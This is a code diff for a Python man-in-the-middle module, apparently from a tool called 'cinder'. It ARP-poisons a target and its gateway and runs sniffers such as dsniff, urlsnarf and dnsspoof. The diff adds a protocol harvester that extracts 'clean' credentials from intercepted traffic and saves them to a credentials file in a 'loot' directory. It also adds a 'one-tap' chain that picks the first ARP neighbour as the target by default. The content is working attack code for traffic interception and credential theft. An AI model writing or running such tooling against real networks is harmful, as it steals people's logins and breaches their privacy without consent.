@@ -27,12 +27,14 @@ from collections import deque
 from dataclasses import dataclass, field
 from pathlib import Path
 
+from . import protoharvest
 from .capability import run, tool
 
 REQUIRED = ("arpspoof",)
 OPTIONAL = ("tcpdump", "dsniff", "urlsnarf", "dnsspoof", "tshark")
 CAPTURE_LIMIT_BYTES = 256 * 1024 * 1024
 CAPTURE_CHECK_SECONDS = 1.0
+WATCHDOG_SECONDS = 1.0
 MAC_RE = re.compile(r"^[0-9a-fA-F]{2}(?::[0-9a-fA-F]{2}){5}$")
 _VIRTUAL = ("lo", "docker", "br-", "veth", "virbr", "tailscale", "tun", "tap",
             "zt", "wg", "dummy")
@@ -344,6 +346,7 @@ def _spawn_reader(argv: list[str]):
         stderr=subprocess.STDOUT,
         stdin=subprocess.DEVNULL,
         text=True,
+        errors="replace",
         bufsize=1,
         start_new_session=True,
     )
@@ -442,6 +445,31 @@ def _feed_loop(proc, feed: Feed, prefix: str = "") -> None:
         pass
 
 
+def _proto_loop(proc, feed: Feed, harvester, cred_handle) -> None:
+    """Parse protocol payloads into clean, de-duplicated credential lines."""
+    if proc is None or proc.stdout is None:
+        return
+    try:
+        for raw in proc.stdout:
+            line = raw.rstrip("\r\n")
+            if not line:
+                continue
+            entry = harvester.feed(line)
+            if entry is None:
+                continue
+            text = entry.line()
+            feed.add(text)
+            if cred_handle is not None:
+                try:
+                    cred_handle.write(json.dumps(entry.to_dict(),
+                                                 sort_keys=True) + "\n")
+                    cred_handle.flush()
+                except OSError:
+                    pass
+    except Exception:
+        pass
+
+
 def _urls_loop(proc, feed: Feed, target: str) -> None:
     """urlsnarf emits CLF lines; keep the ones requested by our target."""
     if proc is None or proc.stdout is None:
@@ -493,6 +521,19 @@ class Session:
     harvest_procs: list = field(default_factory=list, repr=False)
     harvest_threads: list = field(default_factory=list, repr=False)
 
+    protocol: bool = False
+    proto_proc: object = field(default=None, repr=False)
+    proto_thread: object = field(default=None, repr=False)
+    proto_harvester: object = field(default=None, repr=False)
+    cred_saved: str = ""
+    cred_handle: object = field(default=None, repr=False)
+    cred_count: int = 0
+
+    chain: bool = False
+    watchdog_thread: object = field(default=None, repr=False)
+    watchdog_stop: object = field(default_factory=threading.Event,
+                                  repr=False)
+
     dns: bool = False
     dns_domains: str = ""
     dns_ip: str = ""
@@ -509,6 +550,7 @@ class Session:
 
 
 _LOCK = threading.Lock()
+_TEARDOWN_LOCK = threading.Lock()
 _SESSION: Session | None = None
 
 
@@ -577,6 +619,21 @@ def harvest_clear() -> None:
     sess = _SESSION
     if sess is not None and sess.harvest_feed is not None:
         sess.harvest_feed.clear()
+
+
+def protocol_active() -> bool:
+    sess = _SESSION
+    if sess is None or not sess.running or not sess.protocol:
+        return False
+    return sess.proto_proc is not None and sess.proto_proc.poll() is None
+
+
+def credentials() -> list[dict]:
+    """Clean protocol-harvested credentials for the active or last session."""
+    sess = _SESSION
+    if sess is None or sess.proto_harvester is None:
+        return []
+    return [row.to_dict() for row in sess.proto_harvester.entries.values()]
 
 
 HARVEST_READ_BYTES = 2 * 1024 * 1024
@@ -748,7 +805,8 @@ def _validate(iface: str, target: str, gw: str) -> None:
 def start(paths, iface: str, target: str, gw: str,
           capture: bool = True, traffic: bool = True,
           harvest: bool = False, dns: bool = False,
-          dns_domains: str = "", dns_ip: str = "") -> Session:
+          dns_domains: str = "", dns_ip: str = "",
+          protocol: bool = True, chain: bool = False) -> Session:
     """Start poisoning both directions.  Raises MitmError on failure."""
     global _SESSION
     with _LOCK:
@@ -782,8 +840,11 @@ def start(paths, iface: str, target: str, gw: str,
 
         use_capture = bool(capture) and tool("tcpdump") is not None
         use_traffic = bool(traffic) and tool("tcpdump") is not None
-        use_harvest = bool(harvest) and (tool("dsniff") is not None
-                                         or tool("urlsnarf") is not None)
+        use_protocol = (bool(protocol) and bool(harvest)
+                        and tool("tcpdump") is not None)
+        use_harvest = bool(harvest) and (
+            tool("dsniff") is not None or tool("urlsnarf") is not None
+            or use_protocol)
         use_dns = bool(dns) and tool("dnsspoof") is not None
         dns_domains_value = ""
         dns_ip_value = ""
@@ -822,8 +883,8 @@ def start(paths, iface: str, target: str, gw: str,
             capture=use_capture, previous_forward=previous,
             log_path=str(log_path), started=time.monotonic(), running=True,
             log_handle=handle, traffic_filter=f"host {target}",
-            harvest=use_harvest, dns=use_dns,
-            dns_domains=dns_domains_value, dns_ip=dns_ip_value,
+            harvest=use_harvest, dns=use_dns, protocol=use_protocol,
+            dns_domains=dns_domains_value, dns_ip=dns_ip_value, chain=chain,
         )
         if use_capture:
             sess.capture_path = str(root / f"capture-{stamp}.pcap")
@@ -847,6 +908,15 @@ def start(paths, iface: str, target: str, gw: str,
                 os.chmod(sess.harvest_saved, 0o600)
             except OSError:
                 pass
+        if use_protocol:
+            sess.cred_saved = str(root / f"credentials-{stamp}.jsonl")
+            try:
+                Path(sess.cred_saved).touch(mode=0o600, exist_ok=True)
+                os.chmod(sess.cred_saved, 0o600)
+                sess.cred_handle = Path(sess.cred_saved).open(
+                    "a", encoding="utf-8")
+            except OSError:
+                sess.cred_handle = None
         if use_dns:
             sess.dns_saved = str(root / f"dns-{stamp}.log")
             try:
@@ -874,6 +944,7 @@ def start(paths, iface: str, target: str, gw: str,
             f"# capture   {sess.capture_path or 'off'}",
             f"# traffic   {sess.traffic_saved or 'off'}",
             f"# harvest   {sess.harvest_saved or 'off'}",
+            f"# creds     {sess.cred_saved or 'off'}",
             f"# dns       {_dns_summary(sess) or 'off'}",
             "",
         ]
@@ -929,6 +1000,18 @@ def start(paths, iface: str, target: str, gw: str,
                             daemon=True, name=f"cinder-mitm-{name}")
                     sess.harvest_threads.append(worker)
                     worker.start()
+                if use_protocol:
+                    argv = protoharvest.sniffer_argv(iface, target)
+                    handle.write("$ " + " ".join(argv) + "\n")
+                    handle.flush()
+                    sess.proto_harvester = protoharvest.Harvester()
+                    sess.proto_proc = _spawn_reader(argv)
+                    sess.proto_thread = threading.Thread(
+                        target=_proto_loop,
+                        args=(sess.proto_proc, sess.harvest_feed,
+                              sess.proto_harvester, sess.cred_handle),
+                        daemon=True, name="cinder-mitm-protocols")
+                    sess.proto_thread.start()
             if use_dns:
                 argv = dnsspoof_argv(iface, target, sess.dns_hosts)
                 handle.write("$ " + " ".join(argv) + "\n")
@@ -962,6 +1045,10 @@ def start(paths, iface: str, target: str, gw: str,
                 handle.write("# sniffer exited during startup\n")
                 handle.flush()
                 break
+        if sess.proto_proc is not None and sess.proto_proc.poll() is not None:
+            sess.protocol = False
+            if sess.harvest_feed is not None:
+                sess.harvest_feed.add("!protocol sniffer exited during startup")
         if sess.dns_proc is not None and sess.dns_proc.poll() is not None:
             sess.dns = False
             if sess.dns_feed is not None:
@@ -973,6 +1060,8 @@ def start(paths, iface: str, target: str, gw: str,
         atexit.register(stop)
         pids = [proc.pid for proc in sess.procs]
         pids += [proc.pid for proc in sess.harvest_procs]
+        if sess.proto_proc is not None:
+            pids.append(sess.proto_proc.pid)
         if sess.traffic_proc is not None:
             pids.append(sess.traffic_proc.pid)
         if sess.dns_proc is not None:
@@ -996,10 +1085,28 @@ def start(paths, iface: str, target: str, gw: str,
             pass
         handle.write("# running\n")
         handle.flush()
+        if chain:
+            sess.watchdog_thread = threading.Thread(
+                target=_chain_watchdog, args=(sess,), daemon=True,
+                name="cinder-mitm-watchdog")
+            sess.watchdog_thread.start()
         return sess
 
 
 def _teardown(sess: Session, reason: str = "") -> None:
+    """Single-entry rollback so a watchdog and an operator stop cannot race."""
+    if not _TEARDOWN_LOCK.acquire(timeout=5):
+        return
+    try:
+        _teardown_locked(sess, reason)
+    finally:
+        _TEARDOWN_LOCK.release()
+
+
+def _teardown_locked(sess: Session, reason: str = "") -> None:
+    if not sess.running and sess.ended:
+        return
+    sess.watchdog_stop.set()
     sess.capture_stop.set()
     for proc in sess.procs:
         try:
@@ -1038,6 +1145,24 @@ def _teardown(sess: Session, reason: str = "") -> None:
     if sess.harvest_feed is not None:
         sess.harvest_feed.close()
     sess.harvest = False
+    _stop_proc(sess.proto_proc)
+    sess.proto_proc = None
+    if sess.proto_thread is not None:
+        sess.proto_thread.join(timeout=2)
+        sess.proto_thread = None
+    sess.protocol = False
+    handle = sess.cred_handle
+    sess.cred_handle = None
+    if handle is not None:
+        try:
+            handle.flush()
+            handle.close()
+        except Exception:
+            pass
+    watchdog = sess.watchdog_thread
+    if watchdog is not None and watchdog is not threading.current_thread():
+        watchdog.join(timeout=2)
+    sess.watchdog_thread = None
     _stop_proc(sess.dns_proc)
     sess.dns_proc = None
     if sess.dns_thread is not None:
@@ -1096,6 +1221,11 @@ def status_lines(paths=None) -> list[str]:
             f"forward    {_read_forward()}",
             f"uptime     {_duration(sess.uptime)}",
         ]
+        if sess.chain:
+            alive = (sess.watchdog_thread is not None
+                     and sess.watchdog_thread.is_alive())
+            rows.append(f"chain      one-tap · watchdog "
+                        f"{'on' if alive else 'off'}")
         if sess.capture_path:
             size = 0
             try:
@@ -1127,6 +1257,13 @@ def status_lines(paths=None) -> list[str]:
             state = "live" if harvest_active() else (
                 "stopped" if sess.running else "idle")
             rows.append(f"harvest    {state} · {harvest_total()} lines")
+        if sess.protocol:
+            state = "live" if protocol_active() else (
+                "stopped" if sess.running else "idle")
+            count = len(sess.proto_harvester.entries) if sess.proto_harvester else 0
+            rows.append(f"protocol   {state} · {count} clean creds")
+        if sess.cred_saved:
+            rows.append(f"creds      {sess.cred_saved}")
         if sess.dns:
             rows.append(f"dns spoof  {_dns_summary(sess)}")
         rows.append("")
@@ -1136,6 +1273,80 @@ def status_lines(paths=None) -> list[str]:
     if paths is not None:
         rows += ["", "# loot", str(loot_dir(paths))]
     return rows
+
+
+def default_iface() -> str:
+    """The interface a one-tap chain should use."""
+    rows = interfaces()
+    for row in rows:
+        if row.get("carrier") and row.get("default"):
+            return row["name"]
+    for row in rows:
+        if row.get("carrier"):
+            return row["name"]
+    return rows[0]["name"] if rows else ""
+
+
+def chain_defaults() -> dict:
+    """Detect the interface, gateway and a first ARP neighbour for one tap.
+
+    This never probes the network.  When the ARP cache is empty the target is
+    blank and the screen asks the operator to run Discover hosts first.
+    """
+    iface = default_iface()
+    gw = gateway(iface)
+    own = str(interface(iface).get("ipv4", ""))
+    rows = []
+    if iface:
+        rows = [row for row in neighbors(iface)
+                if row["ip"] not in (gw, own)]
+    target = rows[0]["ip"] if rows else ""
+    info = interface(iface)
+    return {
+        "iface": iface,
+        "gateway": gw,
+        "target": target,
+        "own": own,
+        "cidr": info.get("cidr", ""),
+        "neighbors": rows,
+        "ready": bool(iface and gw and target),
+    }
+
+
+def start_chain(paths, iface: str = "", target: str = "", gateway: str = "",
+                capture: bool = True, harvest: bool = True) -> Session:
+    """One-tap poison with defaults and a watchdog for guaranteed cleanup.
+
+    The chain never changes routes or iptables.  It only toggles
+    ``ip_forward`` and starts the scoped sniffers, so rollback is the existing
+    teardown: stop every process and restore the previous forwarding value.
+    """
+    defaults = chain_defaults()
+    iface = iface or defaults["iface"]
+    gateway = gateway or defaults["gateway"]
+    target = target or defaults["target"]
+    if not iface:
+        raise MitmError("no interface with an IPv4 address")
+    if not gateway:
+        raise MitmError("no default gateway on " + iface)
+    if not target:
+        raise MitmError("no ARP neighbour to target; run Discover hosts first")
+    session = start(paths, iface, target, gateway, capture=capture,
+                    harvest=harvest, chain=True)
+    return session
+
+
+def _chain_watchdog(sess: Session) -> None:
+    """Roll the chain back if a core process dies without an operator stop."""
+    while not sess.watchdog_stop.wait(WATCHDOG_SECONDS):
+        if not sess.running:
+            return
+        core = sess.procs[:2]
+        if core and all(proc.poll() is None for proc in core):
+            continue
+        _log_line(sess, "# watchdog: a core process exited; rolling back")
+        _teardown(sess, "watchdog: core process exited")
+        return
 
 
 def _duration(seconds: float) -> str:
